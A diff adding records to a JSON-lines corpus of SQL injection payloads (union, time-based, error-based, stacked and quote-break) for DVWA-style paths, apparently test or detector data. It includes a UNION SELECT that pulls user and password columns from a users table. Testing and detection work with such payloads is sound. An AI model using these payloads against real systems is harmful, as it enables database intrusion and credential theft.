@@ -8,3 +8,8 @@
 {"path": "/vulnerabilities/sqli_blind/", "method": "GET", "location": "cookie", "param": "id", "raw": "0' UNION SELECT user,password FROM users-- ", "decoded": "0' UNION SELECT user,password FROM users-- ", "family": "union"}
 {"path": "/vulnerabilities/sqli_blind/", "method": "GET", "location": "cookie", "param": "id", "raw": "1' AND SLEEP(2)-- ", "decoded": "1' AND SLEEP(2)-- ", "family": "time"}
 {"path": "/vulnerabilities/sqli_blind/", "method": "GET", "location": "cookie", "param": "id", "raw": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
+{"path": "/vulnerabilities/sqli/session-input.php", "method": "POST", "location": "body-form", "param": "id", "raw": "1'; SELECT SLEEP(1)-- ", "decoded": "1'; SELECT SLEEP(1)-- ", "family": "stacked", "follow_up": {"method": "GET", "path": "/vulnerabilities/sqli/"}}
+{"path": "/vulnerabilities/sqli/session-input.php", "method": "POST", "location": "body-form", "param": "id", "raw": "1'#", "decoded": "1'#", "family": "quote_break", "follow_up": {"method": "GET", "path": "/vulnerabilities/sqli/"}}
+{"path": "/vulnerabilities/sqli/session-input.php", "method": "POST", "location": "body-form", "param": "id", "raw": "1')-- ", "decoded": "1')-- ", "family": "quote_break", "follow_up": {"method": "GET", "path": "/vulnerabilities/sqli/"}}
+{"path": "/vulnerabilities/sqli_blind/", "method": "GET", "location": "cookie", "param": "id", "raw": "1'#", "decoded": "1'#", "family": "quote_break"}
+{"path": "/vulnerabilities/sqli_blind/", "method": "GET", "location": "cookie", "param": "id", "raw": "1')-- ", "decoded": "1')-- ", "family": "quote_break"}
